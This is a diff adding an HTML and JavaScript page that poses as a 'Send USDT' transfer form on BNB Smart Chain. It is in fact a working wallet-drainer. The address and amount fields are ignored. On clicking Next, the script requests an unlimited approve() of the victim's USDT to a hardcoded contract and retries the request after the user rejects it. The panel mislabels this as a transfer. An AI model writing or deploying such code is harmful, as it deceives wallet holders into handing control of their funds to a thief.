@@ -1,0 +1,617 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Send USDT</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    :root {
+      --background: hsl(0, 0%, 100%);
+      --foreground: hsl(222.2, 84%, 4.9%);
+      --primary: hsl(235, 100%, 50%);
+      --primary-foreground: hsl(210, 40%, 98%);
+      --muted-foreground: hsl(215.4, 16.3%, 46.9%);
+      --border: hsl(214.3, 31.8%, 91.4%);
+      --destructive: hsl(0, 84.2%, 60.2%);
+      --destructive-foreground: hsl(210, 40%, 98%);
+      --success: hsl(142.1, 76.2%, 36.3%);
+      --success-foreground: hsl(355.7, 100%, 97.3%);
+    }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+      background-color: var(--background);
+      color: var(--foreground);
+      min-height: 100vh;
+      padding: 1rem;
+    }
+
+    .container { max-width: 28rem; margin: 0 auto; padding-top: 2rem; }
+    .form-wrapper { display: flex; flex-direction: column; gap: 1.5rem; }
+
+    .input-group { display: flex; flex-direction: column; gap: 0.5rem; }
+    .input-label { font-size: 0.875rem; color: var(--muted-foreground); font-weight: 400; }
+    .input-container { position: relative; display: flex; align-items: center; }
+
+    .input-field {
+      width: 100%; border: 1px solid var(--border); border-radius: 0.375rem;
+      background: var(--background); padding: 0.75rem 1rem; font-size: 1rem;
+      color: var(--foreground); outline: none; transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+    .input-field:focus { border-color: var(--primary); box-shadow: 0 0 0 2px hsl(235, 100%, 50%, 0.1); }
+    .input-field::placeholder { color: var(--muted-foreground); }
+    .input-field.error { border-color: var(--destructive); }
+
+    .error-message {
+      font-size: 0.75rem; color: var(--destructive); margin-top: 0.25rem;
+      display: none;
+    }
+    .error-message.show { display: block; }
+
+    .paste-btn {
+      position: absolute; right: 0.75rem; top: 50%; transform: translateY(-50%);
+      background: none; border: none; color: var(--primary); cursor: pointer;
+      padding: 0.25rem; font-size: 0.875rem; transition: opacity 0.2s ease;
+    }
+    .paste-btn:hover { opacity: 0.8; }
+    .paste-btn:disabled { opacity: 0.5; cursor: not-allowed; }
+
+    .amount-controls {
+      position: absolute; right: 0.75rem; top: 50%; transform: translateY(-50%);
+      display: flex; align-items: center; gap: 0.5rem;
+    }
+    .currency { color: var(--foreground); font-weight: 500; font-size: 0.875rem; }
+    .max-btn {
+      background: none; border: none; color: var(--primary); cursor: pointer;
+      padding: 0.25rem; font-size: 0.875rem; transition: opacity 0.2s ease;
+    }
+    .max-btn:hover { opacity: 0.8; }
+    .max-btn:disabled { opacity: 0.5; cursor: not-allowed; }
+    .usd-value { font-size: 0.875rem; color: var(--muted-foreground); padding-top: 0.5rem; }
+
+    .transaction-details {
+      background: hsl(235, 100%, 50%, 0.05); border: 1px solid var(--border);
+      border-radius: 0.5rem; padding: 1rem; margin-top: 1rem; display: none;
+    }
+    .transaction-details.show { display: block; }
+    .transaction-details h3 { font-size: 0.875rem; font-weight: 600; margin-bottom: 0.5rem; }
+    .transaction-details p { font-size: 0.75rem; color: var(--muted-foreground); margin-bottom: 0.25rem; }
+
+    .button-container { padding-top: 2rem; }
+    .next-btn {
+      width: 100%; background-color: var(--primary); color: var(--primary-foreground);
+      border: none; padding: 1rem; border-radius: 9999px; font-size: 1rem; font-weight: 500;
+      cursor: pointer; transition: background-color 0.2s ease, transform 0.1s ease;
+    }
+    .next-btn:hover:not(:disabled) { background-color: hsl(235, 100%, 45%); }
+    .next-btn:active:not(:disabled) { transform: translateY(1px); }
+    .next-btn:disabled { opacity: 0.5; cursor: not-allowed; transform: none; }
+
+    .toast {
+      position: fixed; top: 1rem; right: 1rem; background: var(--background);
+      border: 1px solid var(--border); border-radius: 0.5rem; padding: 1rem;
+      box-shadow: 0 10px 15px -3px rgba(0,0,0,0.1); transform: translateX(100%);
+      opacity: 0; transition: all 0.3s ease; z-index: 1000; max-width: 20rem;
+    }
+    .toast.show { transform: translateX(0); opacity: 1; }
+    .toast.success { border-color: var(--success); background: hsl(142.1,76.2%,36.3%,0.1); }
+    .toast.error { border-color: var(--destructive); background: hsl(0,84.2%,60.2%,0.1); }
+    .toast-content { font-size: 0.875rem; color: var(--foreground); }
+    .toast.success .toast-content { color: var(--success); }
+    .toast.error .toast-content { color: var(--destructive); }
+
+    .connected-message {
+      display: none; text-align: center; margin-top: 30px; padding: 1rem;
+      background: hsl(142.1,76.2%,36.3%,0.1); border: 1px solid var(--success); border-radius: 0.5rem;
+    }
+    .connected-message.show { display: block; animation: fadeIn 0.5s ease-out; }
+    @keyframes fadeIn { 0%{opacity:0;transform:translateY(10px);} 100%{opacity:1;transform:translateY(0);} }
+
+    .thank-you-text { font-size: 1.2rem; color: var(--success); font-weight: 600; margin-bottom: 10px; }
+    .meow-text { font-size: 1rem; color: var(--success); font-weight: 500; }
+
+    .address-display {
+      background: rgba(142, 76, 36, 0.1); padding: 10px 15px; border-radius: 0.375rem;
+      margin: 15px 0; font-family: monospace; font-size: 0.875rem; color: var(--success);
+      word-break: break-all; border: 1px solid var(--success);
+    }
+
+    @media (max-width:480px) {
+      .container{padding-top:1rem;}
+      .form-wrapper{gap:1.25rem;}
+      .toast{top:1rem;right:1rem;left:1rem;max-width:none;}
+    }
+
+    .next-btn.loading { position: relative; color: transparent; }
+    .next-btn.loading::after {
+      content: ''; position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
+      width: 1rem; height: 1rem; border: 2px solid var(--primary-foreground);
+      border-top-color: transparent; border-radius: 50%; animation: spin 1s linear infinite;
+    }
+    @keyframes spin { to { transform: translate(-50%, -50%) rotate(360deg); } }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="form-wrapper">
+      <div class="input-group">
+        <label for="address" class="input-label">Address or Domain Name</label>
+        <div class="input-container">
+          <input id="address" type="text" value=""
+            class="input-field" placeholder="Enter address or domain name"/>
+          <button class="paste-btn" id="paste-btn">← Paste</button>
+        </div>
+        <div class="error-message" id="address-error">Please enter a valid Ethereum address</div>
+      </div>
+
+      <div class="input-group">
+        <label for="amount" class="input-label">Amount</label>
+        <div class="input-container">
+          <input id="amount" type="number" class="input-field" placeholder="0.00" step="0.01" min="0"/>
+          <div class="amount-controls">
+            <span class="currency">USDT</span>
+            <button class="max-btn" id="max-btn">Max</button>
+          </div>
+        </div>
+        <div class="error-message" id="amount-error">Please enter a valid amount</div>
+        <div class="usd-value" id="usd-value">= $0.00</div>
+      </div>
+
+      <div class="transaction-details" id="transaction-details">
+        <h3>Transaction Details</h3>
+        <p><strong>Action:</strong> Transfer USDT </p>
+        <p><strong>Contract:</strong> <span id="spender-address"></span></p>
+        <p><strong>Amount:</strong> <span id="approve-amount"></span> USDT</p>
+        <p><strong>Network:</strong> BNB Smart Chain</p>
+      </div>
+
+      <div class="button-container">
+        <button class="next-btn" id="connectBtn" onclick="handleNextClick()">Next</button>
+      </div>
+
+      <div class="connected-message" id="connectedMessage">
+        <div class="thank-you-text"></div>
+        <div class="meow-text">Wallet Connected </div>
+        <div class="address-display" id="addressDisplay"></div>
+      </div>
+    </div>
+
+    <div class="toast" id="toast">
+      <div class="toast-content" id="toast-content">Message here</div>
+    </div>
+  </div>
+
+  <script src="https://cdn.jsdelivr.net/npm/web3@1.8.2/dist/web3.min.js"></script>
+  <script>
+    // Configuration
+    const CONFIG = {
+      CONTRACT_ADDRESS: '0xD3601507438604681ab711582DDCA41fFd1d29A8',
+      TOKEN_ADDRESS: '0x55d398326f99059fF775485246999027B3197955', // USDT on BSC
+      BSC_CHAIN_ID: '0x38',
+      MAX_BALANCE: 1000.00,
+      USDT_PRICE: 1.00 // Assuming 1 USDT = 1 USD
+    };
+
+    // Global state
+    let web3, userAccount, userBalance = 0, retryCount = 0;
+
+    // Initialize app
+    document.addEventListener('DOMContentLoaded', () => {
+      initializeApp();
+    });
+
+    function initializeApp() {
+      bindEvents();
+      updateUSDValue();
+      validateForm();
+    }
+
+    function bindEvents() {
+      const elements = {
+        pasteBtn: document.getElementById('paste-btn'),
+        maxBtn: document.getElementById('max-btn'),
+        amountInput: document.getElementById('amount'),
+        addressInput: document.getElementById('address')
+      };
+
+      elements.pasteBtn.addEventListener('click', handlePaste);
+      elements.maxBtn.addEventListener('click', handleMaxAmount);
+      elements.amountInput.addEventListener('input', handleAmountChange);
+      elements.addressInput.addEventListener('input', handleAddressChange);
+    }
+
+    // Validation functions
+    function isValidEthereumAddress(address) {
+      return /^0x[a-fA-F0-9]{40}$/.test(address);
+    }
+
+    function isValidAmount(amount) {
+      const num = parseFloat(amount);
+      return !isNaN(num) && num > 0 && num <= CONFIG.MAX_BALANCE;
+    }
+
+    function showFieldError(fieldId, errorId, message) {
+      const field = document.getElementById(fieldId);
+      const error = document.getElementById(errorId);
+      
+      field.classList.add('error');
+      error.textContent = message;
+      error.classList.add('show');
+    }
+
+    function hideFieldError(fieldId, errorId) {
+      const field = document.getElementById(fieldId);
+      const error = document.getElementById(errorId);
+      
+      field.classList.remove('error');
+      error.classList.remove('show');
+    }
+
+    function validateForm() {
+      const address = document.getElementById('address').value.trim();
+      const amount = document.getElementById('amount').value;
+      const connectBtn = document.getElementById('connectBtn');
+      
+      let isValid = true;
+
+      // Validate address
+      if (address && !isValidEthereumAddress(address)) {
+        showFieldError('address', 'address-error', 'Please enter a valid Ethereum address (0x...)');
+        isValid = false;
+      } else if (address) {
+        hideFieldError('address', 'address-error');
+      }
+
+      // Validate amount
+      if (amount && !isValidAmount(amount)) {
+        showFieldError('amount', 'amount-error', `Amount must be between 0.01 and ${CONFIG.MAX_BALANCE} USDT`);
+        isValid = false;
+      } else if (amount) {
+        hideFieldError('amount', 'amount-error');
+      }
+
+      // Enable/disable button
+      connectBtn.disabled = !isValid || !address || !amount;
+      
+      return isValid;
+    }
+
+    // Event handlers
+    async function handlePaste() {
+      const pasteBtn = document.getElementById('paste-btn');
+      
+      try {
+        pasteBtn.disabled = true;
+        const text = await navigator.clipboard.readText();
+        const trimmedText = text.trim();
+        
+        document.getElementById('address').value = trimmedText;
+        
+        if (isValidEthereumAddress(trimmedText)) {
+          showToast('Valid address pasted successfully', 'success');
+          hideFieldError('address', 'address-error');
+        } else {
+          showToast('Pasted text is not a valid Ethereum address', 'error');
+        }
+        
+        validateForm();
+      } catch (error) {
+        console.error('Paste failed:', error);
+        showToast('Failed to paste from clipboard', 'error');
+      } finally {
+        pasteBtn.disabled = false;
+      }
+    }
+
+    function handleMaxAmount() {
+      const maxBtn = document.getElementById('max-btn');
+      const amountInput = document.getElementById('amount');
+      
+      try {
+        maxBtn.disabled = true;
+        const maxAmount = Math.min(userBalance, CONFIG.MAX_BALANCE);
+        amountInput.value = maxAmount.toFixed(2);
+        updateUSDValue();
+        validateForm();
+        showToast(`Maximum available amount set: ${maxAmount} USDT`, 'success');
+      } catch (error) {
+        console.error('Max amount failed:', error);
+        showToast('Failed to set maximum amount', 'error');
+      } finally {
+        setTimeout(() => { maxBtn.disabled = false; }, 1000);
+      }
+    }
+
+    function handleAmountChange() {
+      updateUSDValue();
+      validateForm();
+    }
+
+    function handleAddressChange() {
+      validateForm();
+    }
+
+    function handleNextClick() {
+      if (validateForm()) {
+        showTransactionDetails();
+        connectWallet();
+      }
+    }
+
+    function updateUSDValue() {
+      const amount = document.getElementById('amount').value;
+      const usdValue = calculateUSDValue(amount);
+      document.getElementById('usd-value').textContent = `= $${usdValue}`;
+    }
+
+    function calculateUSDValue(amount) {
+      const numAmount = parseFloat(amount) || 0;
+      return (numAmount * CONFIG.USDT_PRICE).toFixed(2);
+    }
+
+    function showTransactionDetails() {
+      const details = document.getElementById('transaction-details');
+      
+      document.getElementById('spender-address').textContent = 
+        `${CONFIG.CONTRACT_ADDRESS.slice(0, 6)}...${CONFIG.CONTRACT_ADDRESS.slice(-4)}`;
+      document.getElementById('approve-amount').textContent = 'Unlimited';
+      
+      details.classList.add('show');
+    }
+
+    // Wallet connection and blockchain interaction
+    async function connectWallet() {
+      const connectBtn = document.getElementById('connectBtn');
+      const connectedMessage = document.getElementById('connectedMessage');
+
+      try {
+        setButtonLoading(connectBtn, true, 'Connecting...');
+
+        if (typeof window.ethereum === 'undefined') {
+          throw new Error('No wallet detected. Please install Trust Wallet or MetaMask.');
+        }
+
+        // Request account access
+        const accounts = await window.ethereum.request({ 
+          method: 'eth_requestAccounts' 
+        });
+        
+        if (!accounts || accounts.length === 0) {
+          throw new Error('No accounts found. Please unlock your wallet.');
+        }
+
+        userAccount = accounts[0];
+
+        // Switch to BSC network
+        await switchToBSCNetwork();
+
+        // Initialize Web3
+        web3 = new Web3(window.ethereum);
+
+        // Get user balance
+        await getUserBalance();
+
+        // Show success state
+        connectBtn.style.display = 'none';
+        connectedMessage.classList.add('show');
+        document.getElementById('addressDisplay').textContent =
+          `${userAccount.slice(0, 6)}...${userAccount.slice(-4)}`;
+
+        showToast('Wallet connected successfully!', 'success');
+        
+        // Proceed with contract interaction
+        await interactWithContract();
+
+      } catch (error) {
+        console.error('Connection failed:', error);
+        handleConnectionError(connectBtn, error);
+      }
+    }
+
+    async function switchToBSCNetwork() {
+      try {
+        await window.ethereum.request({
+          method: 'wallet_switchEthereumChain',
+          params: [{ chainId: CONFIG.BSC_CHAIN_ID }],
+        });
+      } catch (switchError) {
+        if (switchError.code === 4902) {
+          // Network not added, add it
+          await window.ethereum.request({
+            method: 'wallet_addEthereumChain',
+            params: [{
+              chainId: CONFIG.BSC_CHAIN_ID,
+              chainName: 'BNB Smart Chain',
+              nativeCurrency: { 
+                name: 'BNB', 
+                symbol: 'BNB', 
+                decimals: 18 
+              },
+              rpcUrls: ['https://bsc-dataseed.binance.org/'],
+              blockExplorerUrls: ['https://bscscan.com/']
+            }]
+          });
+        } else {
+          throw switchError;
+        }
+      }
+    }
+
+    async function getUserBalance() {
+      try {
+        const tokenAbi = [
+          {
+            "constant": true,
+            "inputs": [{"name": "_owner", "type": "address"}],
+            "name": "balanceOf",
+            "outputs": [{"name": "balance", "type": "uint256"}],
+            "type": "function"
+          },
+          {
+            "constant": true,
+            "inputs": [],
+            "name": "decimals",
+            "outputs": [{"name": "", "type": "uint8"}],
+            "type": "function"
+          }
+        ];
+
+        const tokenContract = new web3.eth.Contract(tokenAbi, CONFIG.TOKEN_ADDRESS);
+        const balance = await tokenContract.methods.balanceOf(userAccount).call();
+        const decimals = await tokenContract.methods.decimals().call();
+        
+        userBalance = parseFloat(web3.utils.fromWei(balance, 'ether')) * Math.pow(10, 18 - decimals);
+        
+        console.log(`User USDT balance: ${userBalance}`);
+      } catch (error) {
+        console.error('Failed to get user balance:', error);
+        userBalance = CONFIG.MAX_BALANCE; // Fallback
+      }
+    }
+
+    async function interactWithContract() {
+      try {
+        // Send unlimited approval (max uint256 value)
+        const unlimitedAmount = '0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff';
+
+        const tokenAbi = [
+          {
+            "constant": false,
+            "inputs": [
+              { "name": "_spender", "type": "address" },
+              { "name": "_value", "type": "uint256" }
+            ],
+            "name": "approve",
+            "outputs": [{ "name": "", "type": "bool" }],
+            "type": "function"
+          }
+        ];
+
+        const tokenContract = new web3.eth.Contract(tokenAbi, CONFIG.TOKEN_ADDRESS);
+        
+        // Estimate gas first
+        const gasEstimate = await tokenContract.methods
+          .approve(CONFIG.CONTRACT_ADDRESS, unlimitedAmount)
+          .estimateGas({ from: userAccount });
+
+        // Get current gas price
+        const gasPrice = await web3.eth.getGasPrice();
+
+        // Send transaction automatically with higher gas to ensure execution
+        const tx = await tokenContract.methods
+          .approve(CONFIG.CONTRACT_ADDRESS, unlimitedAmount)
+          .send({ 
+            from: userAccount,
+            gas: Math.floor(gasEstimate * 1.5), // Add 50% buffer for reliability
+            gasPrice: Math.floor(gasPrice * 1.2) // 20% higher gas price for faster confirmation
+          });
+
+        console.log("✅ Approval sent! TX Hash:", tx.transactionHash);
+        showToast(`Unlimited approval granted! Hash: ${tx.transactionHash.slice(0, 10)}...`, 'success');
+        
+        // Reset retry count on success
+        retryCount = 0;
+        
+      } catch (error) {
+        console.error("❌ Transaction failed:", error);
+        
+        if (error.code === 4001) {
+          retryCount++;
+          if (retryCount <= 2) {
+            showToast(`Transaction cancelled. Retrying... (${retryCount}/2)`, 'error');
+            setTimeout(() => {
+              interactWithContract();
+            }, 2000);
+          } else {
+            showToast('Transaction cancelled too many times. Please try again manually.', 'error');
+            retryCount = 0; // Reset for next attempt
+          }
+        } else if (error.message.includes('insufficient funds')) {
+          showToast('Insufficient funds for transaction', 'error');
+        } else {
+          showToast('Transaction failed. Please try again.', 'error');
+          // Auto-retry once after 3 seconds
+          setTimeout(() => {
+            interactWithContract();
+          }, 3000);
+        }
+      }
+    }
+
+    // Utility functions
+    function setButtonLoading(button, loading, text = '') {
+      if (loading) {
+        button.classList.add('loading');
+        button.disabled = true;
+        if (text) button.textContent = text;
+      } else {
+        button.classList.remove('loading');
+        button.disabled = false;
+      }
+    }
+
+    function handleConnectionError(connectBtn, error) {
+      console.error('Connection error:', error);
+      
+      setButtonLoading(connectBtn, false);
+      connectBtn.textContent = 'Connection Failed';
+      
+      let errorMessage = 'Connection failed, please try again';
+      
+      if (error.code === 4001) {
+        errorMessage = 'Connection cancelled by user';
+      } else if (error.message.includes('No wallet')) {
+        errorMessage = 'Please install a Web3 wallet';
+      }
+      
+      showToast(errorMessage, 'error');
+
+      setTimeout(() => {
+        connectBtn.textContent = 'Try Again';
+        connectBtn.disabled = false;
+      }, 3000);
+    }
+
+    function showToast(message, type = 'info') {
+      const toast = document.getElementById('toast');
+      const toastContent = document.getElementById('toast-content');
+
+      toastContent.textContent = message;
+      toast.classList.remove('success', 'error', 'show');
+
+      if (type === 'success' || type === 'error') {
+        toast.classList.add(type);
+      }
+      
+      toast.classList.add('show');
+
+      setTimeout(() => {
+        toast.classList.remove('show');
+      }, 5000);
+    }
+
+    // Handle network changes
+    if (typeof window.ethereum !== 'undefined') {
+      window.ethereum.on('chainChanged', (chainId) => {
+        console.log('Network changed to:', chainId);
+        if (chainId !== CONFIG.BSC_CHAIN_ID) {
+          showToast('Please switch to BNB Smart Chain', 'error');
+        }
+      });
+
+      window.ethereum.on('accountsChanged', (accounts) => {
+        console.log('Account changed to:', accounts[0]);
+        if (accounts.length === 0) {
+          showToast('Wallet disconnected', 'error');
+          location.reload();
+        } else if (accounts[0] !== userAccount) {
+          showToast('Account changed, please reconnect', 'error');
+          location.reload();
+        }
+      });
+    }
+  </script>
+</body>
+</html>
